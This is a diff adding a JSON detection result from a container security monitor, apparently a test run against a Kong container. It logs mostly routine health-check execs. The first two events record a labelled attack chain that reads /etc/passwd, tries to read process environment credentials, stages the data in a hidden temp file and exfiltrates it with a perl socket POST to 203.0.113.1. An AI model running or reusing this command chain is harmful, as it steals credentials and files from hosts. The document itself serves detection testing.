@@ -1,0 +1,428 @@
+{
+  "incident": null,
+  "run": {
+    "allowlist_set_hash": "4f53cda18c2baa0c0354bb5f9a3ecbe5ed12ab4d8e11ba873c2f11161202b945",
+    "applied_allowlist_ids": [],
+    "created_at": "2026-12-19T02:30:45.043002Z",
+    "custom_ruleset_hash": "4f53cda18c2baa0c0354bb5f9a3ecbe5ed12ab4d8e11ba873c2f11161202b945",
+    "image_digest": "kong@sha256:f2cccb9b64462d9017736df2590b33c0f7a193e02759e66a2fec80beb739140b",
+    "incident_created": false,
+    "matches_count": 21,
+    "result": {
+      "anomaly_score": 0.276767711373,
+      "confidence_level": "high",
+      "confidence_score": 0.833333333333,
+      "custom_ruleset_hash": "4f53cda18c2baa0c0354bb5f9a3ecbe5ed12ab4d8e11ba873c2f11161202b945",
+      "incident_eligible": false,
+      "matches": [
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_create",
+            "command": "/bin/sh -c echo porygon-chain-step=recon; while IFS= read -r l; do :; done < /etc/passwd; echo porygon-chain-step=credential; head -c 65536 /proc/1/environ >/dev/null && echo porygon-cred-read=/proc/1/environ || echo porygon-cred-denied=/proc/1/environ; echo porygon-chain-step=stage; while IFS= read -r l; do echo \"$l\"; done < /etc/passwd > /tmp/.cache-sess; echo porygon-chain-step=exfiltrate; perl -MIO::Socket::INET -e 'open(F,\"<\",\"/tmp/.cache-sess\") or die; local $/; my $b=<F>; my $s=IO::Socket::INET->new(PeerAddr=>\"203.0.113.1\",PeerPort=>80,Proto=>\"tcp\",Timeout=>5) or die \"connect failed: $!\\n\"; print $s \"POST /exfil HTTP/1.0\\r\\nHost: 203.0.113.1\\r\\nContent-Length: \".length($b).\"\\r\\n\\r\\n$b\"; print <$s>;'; echo porygon-chain-step=clean-up; rm -f /tmp/.cache-sess"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:05.043702+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "982f10afad795152f62eb70d152f3f5b62e5643b39a662dd8f5e8efc4178179e",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_create occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_start",
+            "command": "/bin/sh -c echo porygon-chain-step=recon; while IFS= read -r l; do :; done < /etc/passwd; echo porygon-chain-step=credential; head -c 65536 /proc/1/environ >/dev/null && echo porygon-cred-read=/proc/1/environ || echo porygon-cred-denied=/proc/1/environ; echo porygon-chain-step=stage; while IFS= read -r l; do echo \"$l\"; done < /etc/passwd > /tmp/.cache-sess; echo porygon-chain-step=exfiltrate; perl -MIO::Socket::INET -e 'open(F,\"<\",\"/tmp/.cache-sess\") or die; local $/; my $b=<F>; my $s=IO::Socket::INET->new(PeerAddr=>\"203.0.113.1\",PeerPort=>80,Proto=>\"tcp\",Timeout=>5) or die \"connect failed: $!\\n\"; print $s \"POST /exfil HTTP/1.0\\r\\nHost: 203.0.113.1\\r\\nContent-Length: \".length($b).\"\\r\\n\\r\\n$b\"; print <$s>;'; echo porygon-chain-step=clean-up; rm -f /tmp/.cache-sess"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:05.047807+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "85cdbeef43194b8832e68b7d10dabda4ba5b6852d827e2813ed00935de001347",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_start occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_die",
+            "command": "kong docker-start"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:05.144227+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "de0277e11096641495c50cda39aa8484ceec55631087d3081206eb4e7bed542f",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_die occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_create",
+            "command": "/bin/sh -c bash -c 'exec 3<>/dev/tcp/127.0.0.1/8001 && printf \"GET /status HTTP/1.0\\r\\nHost: localhost\\r\\n\\r\\n\" >&3 && head -n 1 <&3 | grep -qE \" [234][0-9][0-9] \"'"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:06.428628+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "4f81bb302f323a0eff19116117ab74b122aad3736669381c28823bd6c536839c",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_create occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_start",
+            "command": "/bin/sh -c bash -c 'exec 3<>/dev/tcp/127.0.0.1/8001 && printf \"GET /status HTTP/1.0\\r\\nHost: localhost\\r\\n\\r\\n\" >&3 && head -n 1 <&3 | grep -qE \" [234][0-9][0-9] \"'"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:06.428798+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "6747af7b500b2d006e9ddca8c9fc9b5ff069b5d58f354f5a356fadb1a8fa7e14",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_start occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_die",
+            "command": "kong docker-start"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:06.466960+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "276af1b5cad0e86f0e298a96e8e8a8082fae7ece2a8b4a7c5e4bbf98b3e787cc",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_die occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_create",
+            "command": "/bin/sh -c bash -c 'exec 3<>/dev/tcp/127.0.0.1/8001 && printf \"GET /status HTTP/1.0\\r\\nHost: localhost\\r\\n\\r\\n\" >&3 && head -n 1 <&3 | grep -qE \" [234][0-9][0-9] \"'"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:16.468919+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "5317c19c571fb4e8836b7253cffbd8d3585470f11ecd2ec83c084ddaa04210b0",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_create occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_start",
+            "command": "/bin/sh -c bash -c 'exec 3<>/dev/tcp/127.0.0.1/8001 && printf \"GET /status HTTP/1.0\\r\\nHost: localhost\\r\\n\\r\\n\" >&3 && head -n 1 <&3 | grep -qE \" [234][0-9][0-9] \"'"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:16.469088+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "ff7f6bf3d315fa568ddf573763e6fdc58b4f4049e9a8f9f5ff1e2720c4c3cabe",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_start occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_die",
+            "command": "kong docker-start"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:16.502633+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "50418e7728c77745e802baa519f4556249a0cc7dd7532bd6b554dfca362f7886",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_die occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_create",
+            "command": "/bin/sh -c bash -c 'exec 3<>/dev/tcp/127.0.0.1/8001 && printf \"GET /status HTTP/1.0\\r\\nHost: localhost\\r\\n\\r\\n\" >&3 && head -n 1 <&3 | grep -qE \" [234][0-9][0-9] \"'"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:26.504342+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "63d0d85e05054cfb03000a6fdd1e955b8a0525c41bd63f74d0e34ceaf47bd8a7",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_create occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_start",
+            "command": "/bin/sh -c bash -c 'exec 3<>/dev/tcp/127.0.0.1/8001 && printf \"GET /status HTTP/1.0\\r\\nHost: localhost\\r\\n\\r\\n\" >&3 && head -n 1 <&3 | grep -qE \" [234][0-9][0-9] \"'"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:26.505184+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "c9b9a96d2a4a5c066ba5c60fec73b1354f516ea17fe7922d42706e08c1266926",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_start occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_die",
+            "command": "kong docker-start"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:26.564979+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "29e6ef371a9952e933dba31a362996e7f58213b87fd4da133d4d5021215bb46e",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_die occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_create",
+            "command": "/bin/sh -c bash -c 'exec 3<>/dev/tcp/127.0.0.1/8001 && printf \"GET /status HTTP/1.0\\r\\nHost: localhost\\r\\n\\r\\n\" >&3 && head -n 1 <&3 | grep -qE \" [234][0-9][0-9] \"'"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:36.566992+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "52341cbfd5692d8d4e7592f6d364341395959c19f2287e8ad230d6ebe4d0e0dc",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_create occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_start",
+            "command": "/bin/sh -c bash -c 'exec 3<>/dev/tcp/127.0.0.1/8001 && printf \"GET /status HTTP/1.0\\r\\nHost: localhost\\r\\n\\r\\n\" >&3 && head -n 1 <&3 | grep -qE \" [234][0-9][0-9] \"'"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:36.567394+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "6b28fa8cac55f44ce22cc9bd1b94039757b256725f8eab2fc3166b532ee4ec15",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_start occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_die",
+            "command": "kong docker-start"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:36.619104+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "28c96c48dba36a7786b3fc06560c537cb03de7dcabdd073ea247b006eebad8ba",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_die occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_create",
+            "command": "/bin/sh -c bash -c 'exec 3<>/dev/tcp/127.0.0.1/8001 && printf \"GET /status HTTP/1.0\\r\\nHost: localhost\\r\\n\\r\\n\" >&3 && head -n 1 <&3 | grep -qE \" [234][0-9][0-9] \"'"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:46.619556+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "7c358aa1b09e607d422b6fea63052862c962d55a1c5c066d80b1026230d52841",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_create occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_start",
+            "command": "/bin/sh -c bash -c 'exec 3<>/dev/tcp/127.0.0.1/8001 && printf \"GET /status HTTP/1.0\\r\\nHost: localhost\\r\\n\\r\\n\" >&3 && head -n 1 <&3 | grep -qE \" [234][0-9][0-9] \"'"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:46.619684+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "d3d036762210abc5fb66a51072b0d12a7e4c3e7c26776ee907e4cdbaa2e5e199",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_start occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_die",
+            "command": "kong docker-start"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:46.650849+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "893c61c9816f621dd6bb9ddf1e3f300497594f470953ea8b38432b624654d43d",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_die occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_create",
+            "command": "/bin/sh -c bash -c 'exec 3<>/dev/tcp/127.0.0.1/8001 && printf \"GET /status HTTP/1.0\\r\\nHost: localhost\\r\\n\\r\\n\" >&3 && head -n 1 <&3 | grep -qE \" [234][0-9][0-9] \"'"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:56.651718+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "02e7b55c653b9a05bea2615bd9e0731d1f443fd2021c8735f156f69e6b414a97",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_create occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_start",
+            "command": "/bin/sh -c bash -c 'exec 3<>/dev/tcp/127.0.0.1/8001 && printf \"GET /status HTTP/1.0\\r\\nHost: localhost\\r\\n\\r\\n\" >&3 && head -n 1 <&3 | grep -qE \" [234][0-9][0-9] \"'"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:56.651930+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "1f7bff38fcee466f620c05e2ab82cced05334fdf3bb731639616dcad1ec8c40e",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_start occurred."
+        },
+        {
+          "category": "container-control",
+          "confidence_weight": 0.95,
+          "container_id": "add236b87693519793b9bf38e867fa25ec6c6e66ae9354ca831079be767fa4ec",
+          "description": "Docker exec activity occurred during the observation window.",
+          "details": {
+            "action": "exec_die",
+            "command": "kong docker-start"
+          },
+          "incident_eligible": false,
+          "name": "Docker Exec Activity",
+          "occurred_at": "2026-12-19T02:29:56.688473+00:00",
+          "rule_id": "POR-DET-006",
+          "severity_weight": 0.35,
+          "source_id": "4ecd01a1b097eb21cc93bcb49232e6b539a34d59992a44042eb693b3891c39a8",
+          "source_type": "runtime_event",
+          "summary": "Docker container action exec_die occurred."
+        }
+      ],
+      "metrics": {
+        "additional_unseen_executables": 0,
+        "correlation_window_seconds": 120,
+        "eligible_matches": 0,
+        "informational_matches": 21,
+        "process_events": 28,
+        "runtime_events": 21,
+        "source_types": [
+          "runtime_event"
+        ],
+        "suppressed_matches": 0
+      },
+      "rule_errors": [],
+      "ruleset_hash": "dfb4e9343108adb77b1a42d72438bc55b4aad3e267770fed9c9440522a8cbbf2",
+      "ruleset_version": "porygon.detection.v1",
+      "severity_level": "low",
+      "severity_score": 0.069191927843,
+      "status": "findings_only",
+      "summary": "Only informational evidence matched; no incident was created.",
+      "suppressed_matches": []
+    },
+    "ruleset_hash": "dfb4e9343108adb77b1a42d72438bc55b4aad3e267770fed9c9440522a8cbbf2",
+    "ruleset_version": "porygon.detection.v1",
+    "run_id": "56a0b3a7-28c0-4fe3-8c41-d5a7deeb087e",
+    "run_key": "907fece55812d0112bf83e65902d0b1b53ce7b5ad29e9aabb4efc23c2305adfa",
+    "score_id": "023ea7e0-96c5-4452-9799-11e7a0f586a6",
+    "status": "findings_only",
+    "window_end": "2026-12-19T02:30:00Z",
+    "window_start": "2026-12-19T02:29:00Z"
+  },
+  "timeline": []
+}
